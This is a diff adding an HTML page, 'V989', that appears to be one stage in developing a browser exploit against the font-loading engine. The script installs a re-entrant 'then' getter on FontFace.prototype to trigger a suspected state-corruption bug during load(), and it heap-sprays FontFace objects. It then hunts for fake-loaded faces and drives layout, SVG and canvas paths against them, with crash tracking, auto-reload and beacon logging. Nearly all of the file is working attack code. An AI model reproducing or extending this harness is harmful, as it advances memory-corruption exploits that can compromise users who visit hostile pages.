@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V989 - FontFace fake-loaded: text match/reflow + rule remove/re-add transitions</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:15px; margin:0 0 6px; }
+  p  { color:#8b949e; font-size:12px; margin:4px 0 10px; line-height:1.55; }
+  pre { font-size:12px; white-space:pre-wrap; }
+  code { color:#c9d1d9; background:#21262d; padding:1px 5px; border-radius:4px; }
+  .key { border-left:3px solid #d29922; padding-left:8px; }
+</style>
+</head>
+<body>
+<h1>V989 - fake-loaded CSSFontFace: font matching/reflow + @font-face rule remove/re-add</h1>
+
+<p class="key">
+<b>Goal (priority 1):</b> after V988 (events/clear/re-inject safe), exercise <b>font matching and layout</b>
+paths against a fake-<code>loaded</code> sprayed face (<code>m_status=Success</code>, <code>m_font=null</code>)
+and <b>connected-rule lifecycle</b> transitions:<br>
+1) <b>Match/reflow</b>: DOM, SVG text and Canvas 2D elements using the hit family; repeated reflow/measure
+(<code>getBoundingClientRect</code>, <code>getComputedTextLength</code>/<code>getBBox</code>, <code>measureText</code>)
+while mutating content/size.<br>
+2) <b>Rule remove</b>: remove the re-injected <code>@font-face</code> style and the victim's CSS rule/style,
+then reflow/match again.<br>
+3) <b>Rule re-add/cycle</b>: re-inject rules for the hit family (varying weight/display), reflow after each.<br>
+Each step bracketed by <code>PHASE</code> beacons. <code>&arm=0</code> baseline. <code>&k=N</code> spray (64).
+</p>
+
+<pre id="out">starting...</pre>
+<div id="host" style="position:absolute;left:-9999px;top:0;"></div>
+
+<script>
+'use strict';
+
+var SEEK = location.pathname;
+var RUN = 'r' + Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 7);
+var Q = function (k, d) { var m = location.search.match(new RegExp('[?&]' + k + '=(\\d+)')); return m ? parseInt(m[1], 10) : d; };
+var K = Math.min(Math.max(Q('k', 64), 8), 256);
+var ARM = location.search.indexOf('arm=0') < 0;
+var STOP = location.search.indexOf('stop=1') >= 0;
+var MAXLOADS = Math.min(Math.max(Q('maxloads', 8), 4), 40);
+var KSUF = Date.now().toString(36).slice(-5) + Math.random().toString(36).slice(2, 5);
+var FAMILY = 'v989v' + KSUF;
+var KFAMPREFIX = 'v989k' + KSUF;
+
+function lsGet(k) { try { return window.localStorage.getItem('v989_' + k); } catch (e) { return null; } }
+function lsSet(k, v) { try { window.localStorage.setItem('v989_' + k, String(v)); } catch (e) {} }
+function lsDel(k) { try { window.localStorage.removeItem('v989_' + k); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V989-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 460)) +
+          '&run=' + encodeURIComponent(RUN) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+
+var O = document.getElementById('out');
+var HOST = document.getElementById('host');
+function say(s) { O.textContent += '\n' + s; }
+function errOf(e) { return e ? String(e.name || 'Error') + ':' + String(e.message || '').slice(0, 80) : 'none'; }
+function safeProp(obj, name) {
+  try { var v = obj[name]; return (v == null) ? String(v) : String(v).slice(0, 80); }
+  catch (e) { return 'ERR:' + errOf(e); }
+}
+function phase(name, extra) { bks('PHASE', 'p=' + name + (extra ? ',' + extra : '')); }
+function reloadSoon(ms) {
+  if (STOP) { bks('STOPPED', 'no reload (stop=1)'); return; }
+  setTimeout(function () {
+    location.href = SEEK + '?op=auto&k=' + K + '&maxloads=' + MAXLOADS + (ARM ? '' : '&arm=0') + '&r=' + Date.now();
+  }, ms);
+}
+
+var VICT = [], KFACES = [], TRIG_FIRED = 0, LIVE_TRIGGER = false, ACTIVE = null;
+
+function findCssFace(family) {
+  try { var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      if (String(e.value.family).replace(/['"]/g, '') === family) return e.value;
+    }
+  } catch (e2) {}
+  return null;
+}
+
+function makeVictim(tag) {
+  var fam = FAMILY + tag;
+  var st = document.createElement('style');
+  st.id = 'v989style_' + tag;
+  st.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); }";
+  document.head.appendChild(st);
+  document.body.offsetHeight;
+  var rule = null;
+  try { rule = st.sheet.cssRules[0]; } catch (e) {}
+  var f = findCssFace(fam);
+  return { style: st, rule: rule, face: f, fam: fam };
+}
+
+function doFaceSpray(stage, n) {
+  var faces = [], made = 0, i, f;
+  for (i = 0; i < n; i++) {
+    try {
+      f = new FontFace(KFAMPREFIX + 's' + stage + '_' + i, 'local("Nope' + KSUF + i + '")');
+      document.fonts.add(f);
+      faces.push(f); made++;
+    } catch (e) { bks('SPRAYERR', 'stage=' + stage + ',i=' + i + ',' + errOf(e)); break; }
+  }
+  KFACES = KFACES.concat(faces);
+  bks('FACEWAVE', 'stage=' + stage + ',k=' + n + ',made=' + made);
+}
+
+function installGetter() {
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function () {
+        if (!LIVE_TRIGGER) return undefined;
+        TRIG_FIRED++;
+        if (TRIG_FIRED > 1) return undefined;
+        if (!ARM) return undefined;
+        try {
+          var v = ACTIVE;
+          bks('CASCADE-STAGE', 'stage=1,victim=' + (v ? v.fam : '?') + ',status=' + (v && v.face ? v.face.status : '?'));
+          if (v && v.rule) { try { v.rule.style.setProperty('font-weight', 'bold'); } catch (eR) {} }
+          document.body.offsetHeight;
+          doFaceSpray(1, K);
+        } catch (e) { bks('TRIGERR', errOf(e)); }
+        return undefined;
+      }, configurable: true
+    });
+  } catch (e) { bks('ERR', 'defineProperty:' + errOf(e)); }
+}
+
+function scanFaces() {
+  var hits = [], total = 0, hitFaces = [];
+  try { var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      var f = e.value, fam = String(f.family).replace(/['"]/g, '');
+      if (fam.indexOf(KFAMPREFIX) !== 0) continue;
+      total++;
+      var s = String(f.status), idxStr = fam.slice(KFAMPREFIX.length);
+      if (s === 'loaded' || s === 'error') { hits.push(idxStr + ':' + s); hitFaces.push({ f: f, idx: idxStr, s: s, fam: fam }); }
+    }
+  } catch (e2) { bks('FSCANERR', errOf(e2)); }
+  bks('FACESCAN', 'k=' + K + ',total=' + total + ',hits=' + hits.length + ',trig=' + TRIG_FIRED +
+      ',victimFace=' + (VICT[0] && VICT[0].face ? VICT[0].face.status : '?') +
+      ',fonts=' + (function(){try{return document.fonts.size;}catch(e3){return '?';}})());
+  if (hits.length) bks('HIT', 'STATUS-WRITEBACK:' + hits.join('|').slice(0, 380)); else bks('NOHIT', 'no writeback');
+  return hitFaces;
+}
+
+function snap(label, face, fam) {
+  var has = 'NA', sz = '?';
+  try { has = document.fonts.has(face); } catch (e) { has = 'ERR:' + errOf(e); }
+  try { sz = document.fonts.size; } catch (e2) {}
+  bks(label, 'fonts.status=' + safeProp(document.fonts, 'status') + ',size=' + sz + ',has=' + has +
+      ',face.status=' + safeProp(face, 'status') + ',check=' + (function(){try{return document.fonts.check('48px "'+fam+'"','HELLO');}catch(e){return 'ERR:'+errOf(e);}})());
+}
+
+function doMatchMeasure(kind, fam, tag) {
+  var info = [];
+  try {
+    var d = document.createElement('div');
+    d.style.cssText = "font-family:'" + fam + "',sans-serif;font-size:48px;line-height:1.2;";
+    d.textContent = 'HELLO WWW iii 0123456789 ' + tag;
+    HOST.appendChild(d);
+    document.body.offsetHeight;
+    var r = d.getBoundingClientRect();
+    info.push('dom=' + Math.round(r.width) + 'x' + Math.round(r.height));
+  } catch (e) { info.push('dom=' + errOf(e)); }
+  try {
+    var svg = document.createElementNS('http://www.w3.org/2000/svg', 'svg');
+    svg.setAttribute('width', '400'); svg.setAttribute('height', '80');
+    var t = document.createElementNS('http://www.w3.org/2000/svg', 'text');
+    t.setAttribute('x', '10'); t.setAttribute('y', '50');
+    t.setAttribute('font-family', fam + ', sans-serif');
+    t.setAttribute('font-size', '48');
+    t.textContent = 'SVG HELLO ' + tag;
+    svg.appendChild(t); HOST.appendChild(svg);
+    document.body.offsetHeight;
+    var len = 0, bb = null;
+    try { len = t.getComputedTextLength(); } catch (e1) { len = -1; }
+    try { bb = t.getBBox(); } catch (e2) { bb = null; }
+    info.push('svgLen=' + Math.round(len) + ',svgBox=' + (bb ? (Math.round(bb.width)+'x'+Math.round(bb.height)) : 'na'));
+  } catch (e) { info.push('svg=' + errOf(e)); }
+  try {
+    var c = document.createElement('canvas'); c.width = 320; c.height = 80;
+    var ctx = c.getContext('2d');
+    ctx.font = '48px "' + fam + '", sans-serif';
+    var m = ctx.measureText('CANVAS HELLO ' + tag);
+    ctx.fillText('CANVAS HELLO ' + tag, 5, 50);
+    var dta = ctx.getImageData(0, 0, 320, 80).data;
+    var nz = 0; for (var i = 3; i < dta.length; i += 16) { if (dta[i] !== 0) nz++; }
+    info.push('mtw=' + Math.round(m.width) + ',nz=' + nz);
+  } catch (e) { info.push('cv=' + errOf(e)); }
+  bks(kind + '-MEASURE', 'tag=' + tag + ',' + info.join(','));
+}
+
+function runBattery(face, idx, kind, fam) {
+  bks(kind + '-FACE', 'idx=' + idx + ',status=' + safeProp(face, 'status') + ',fam=' + fam);
+
+  phase(kind + ':match-setup');
+  doMatchMeasure(kind, fam, 'setup');
+  snap(kind + '-SNAP0', face, fam);
+
+  phase(kind + ':reflow-loop');
+  try {
+    for (var i = 0; i < 6; i++) {
+      doMatchMeasure(kind, fam, 'r' + i);
+      document.body.offsetHeight;
+    }
+  } catch (e) { bks(kind + '-REFLOWERR', errOf(e)); }
+  snap(kind + '-SNAP1', face, fam);
+
+  phase(kind + ':css-reinject');
+  var reinjStyle = null;
+  try {
+    reinjStyle = document.createElement('style');
+    reinjStyle.id = 'v989reinject';
+    reinjStyle.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); font-display: swap; }";
+    document.head.appendChild(reinjStyle);
+    document.body.offsetHeight;
+  } catch (e) { bks(kind + '-REINJECTERR', errOf(e)); }
+  bks(kind + '-REINJECT', 'done');
+  doMatchMeasure(kind, fam, 'after-reinject');
+  snap(kind + '-SNAP2', face, fam);
+
+  phase(kind + ':rule-remove');
+  try { if (reinjStyle && reinjStyle.parentNode) reinjStyle.parentNode.removeChild(reinjStyle); } catch (e1) { bks(kind + '-RMERR1', errOf(e1)); }
+  try { if (VICT[0] && VICT[0].style && VICT[0].style.parentNode) VICT[0].style.parentNode.removeChild(VICT[0].style); } catch (e2) { bks(kind + '-RMERR2', errOf(e2)); }
+  document.body.offsetHeight;
+  bks(kind + '-RULESREMOVED', 'done');
+  doMatchMeasure(kind, fam, 'after-remove');
+  snap(kind + '-SNAP3', face, fam);
+
+  phase(kind + ':rule-readd-cycle');
+  try {
+    var st2 = document.createElement('style');
+    st2.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); font-weight: 700; font-display: block; }";
+    document.head.appendChild(st2);
+    document.body.offsetHeight;
+    doMatchMeasure(kind, fam, 'readd-b');
+    var st3 = document.createElement('style');
+    st3.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); font-weight: 400; font-display: optional; }";
+    document.head.appendChild(st3);
+    document.body.offsetHeight;
+    doMatchMeasure(kind, fam, 'readd-o');
+  } catch (e) { bks(kind + '-READDCYCLEERR', errOf(e)); }
+  snap(kind + '-SNAP4', face, fam);
+
+  phase(kind + ':post-status');
+  bks(kind + '-POST', 'fonts.status=' + safeProp(document.fonts, 'status') + ',face.status=' + safeProp(face, 'status') +
+      ',fonts=' + (function(){try{return document.fonts.size;}catch(e){return '?';}})());
+
+  bks(kind + '-BATTERYDONE', 'idx=' + idx);
+}
+
+function triesOf() { var t = parseInt(lsGet('tries') || '0', 10); return isNaN(t) ? 0 : t; }
+function bumpTry() { var t = triesOf() + 1; lsSet('tries', t); return t; }
+
+function main() {
+  if (location.search.indexOf('reset=1') >= 0) {
+    lsDel('pending'); lsDel('loads'); lsDel('tries'); lsDel('phase');
+    bks('RESET', 'cleared');
+    say('cleared. reopening in 1.5s...');
+    setTimeout(function () {
+      location.href = SEEK + '?op=auto&k=' + K + '&maxloads=' + MAXLOADS + (ARM ? '' : '&arm=0') + '&r=' + Date.now();
+    }, 1500);
+    return;
+  }
+
+  var loads = parseInt(lsGet('loads') || '0', 10) + 1;
+  lsSet('loads', loads);
+  if (loads > MAXLOADS) { lsSet('phase', 'done'); bks('GIVEUP', 'loads=' + loads); say('give up - reset with ?reset=1'); return; }
+  var pend = lsGet('pending');
+  if (pend) { lsDel('pending'); bks('CRASH', 'pending=' + pend + ',try=' + triesOf() + ',load=' + loads); say('CRASH ' + pend); reloadSoon(4000); return; }
+  if (lsGet('phase') === 'done') { say('done. reset with ?reset=1'); bks('ALREADY', 'done'); return; }
+
+  var tryN = bumpTry();
+  bks('ENV', 'k=' + K + ',arm=' + (ARM ? 1 : 0) + ',try=' + tryN + ',load=' + loads + ',devMs=' + Date.now() + ',ua=' + navigator.userAgent.slice(0, 90));
+  bks('BOOT', 'load=' + loads + ',try=' + tryN + ',family=' + FAMILY);
+
+  VICT = [];
+  var v0 = makeVictim('m0');
+  if (!v0.face) { bks('ERR', 'NO-FACE stage=0'); reloadSoon(4000); return; }
+  VICT.push(v0);
+  bks('SETUP', 'victims=1,status=' + v0.face.status + ',rule=' + (v0.rule ? 'yes' : 'no'));
+
+  installGetter();
+
+  lsSet('pending', 'v989:try=' + tryN + ':devMs=' + Date.now());
+  bks('LOADPRE', 'eager-loaded-access then face.load');
+
+  var p;
+  try {
+    ACTIVE = VICT[0];
+    var eager = VICT[0].face.loaded;
+    bks('EAGER', 'face.loaded accessed,type=' + (eager && eager.constructor ? eager.constructor.name : typeof eager));
+    LIVE_TRIGGER = true;
+    p = VICT[0].face.load();
+    LIVE_TRIGGER = false;
+  } catch (e) {
+    LIVE_TRIGGER = false; lsDel('pending'); bks('LOADERR', errOf(e)); reloadSoon(4000); return;
+  }
+
+  var SCANNED = false;
+  function after() {
+    if (SCANNED) return; SCANNED = true;
+    try {
+      bks('DONE', 'try=' + tryN + ' complete,trig=' + TRIG_FIRED);
+      say('done trig=' + TRIG_FIRED);
+      setTimeout(function () {
+        if (!ARM) { try { doFaceSpray(1, K); } catch (eS) { bks('SPRAYERR', 'baseline:' + errOf(eS)); } }
+        var hits = [];
+        try { hits = scanFaces(); } catch (e1) { bks('SCANERR', errOf(e1)); }
+        try { delete FontFace.prototype.then; } catch (e2) {}
+        if (ARM && hits.length) {
+          var pick = hits[0];
+          for (var hi = 0; hi < hits.length; hi++) { if (hits[hi].s === 'loaded') { pick = hits[hi]; break; } }
+          runBattery(pick.f, pick.idx, 'HIT', pick.fam);
+        } else if (!ARM && KFACES.length) {
+          runBattery(KFACES[0], 's1_0', 'BASE', safeProp(KFACES[0], 'family').replace(/['"]/g, ''));
+        }
+        setTimeout(function () { lsDel('pending'); bks('RELEASED', 'pending cleared after grace'); reloadSoon(300); }, 3000);
+      }, 700);
+    } catch (e) { bks('FATAL', errOf(e)); lsDel('pending'); reloadSoon(4000); }
+  }
+
+  try { p.then(after, after); } catch (e) { try { p.then(after)['catch'](after); } catch (e2) { after(); } }
+}
+
+try { main(); } catch (e) { bks('FATAL', String(e && (e.message || e)).slice(0, 200)); say('FATAL ' + e); }
+</script>
+</body>
+</html>
